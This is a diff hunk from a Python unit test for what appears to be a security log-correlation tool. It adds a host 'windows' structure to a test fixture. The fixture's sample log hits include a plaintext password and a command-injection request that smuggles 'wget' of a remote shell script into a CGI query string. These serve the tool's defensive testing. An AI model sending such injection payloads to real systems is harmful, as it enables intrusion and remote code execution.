@@ -738,6 +738,12 @@ class NoLinkTest(unittest.TestCase):
             return {"id": f"d{i}", "rule": rule, "title": title, "source": src, "t0": h * H, "t1": None, "count": 1,
                     "sev": "high", "criterion": "", "detail": "", "hits": [i]}
         res = {"period": [0, 600 * H - 1],
+               "windows": {
+                   "vault": {"values": [{"typ": "host", "value": "vault-01", "new": True, "driver": True}],
+                             "drivers": [], "others": 0, "new": 0},
+                   "logs": {"values": [{"typ": "host", "value": "web-01", "new": True, "driver": True}],
+                            "drivers": [], "others": 0, "new": 0},
+               },
                "hits": [{"t": 245 * H + 960, "host": "vault-01", "raw": "password=Winter2026x"},
                         {"t": 369 * H, "host": "web-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"}],
                "findings": [new("vault", 245), new("syslog", 263), new("nginx", 263), new("waf", 263),
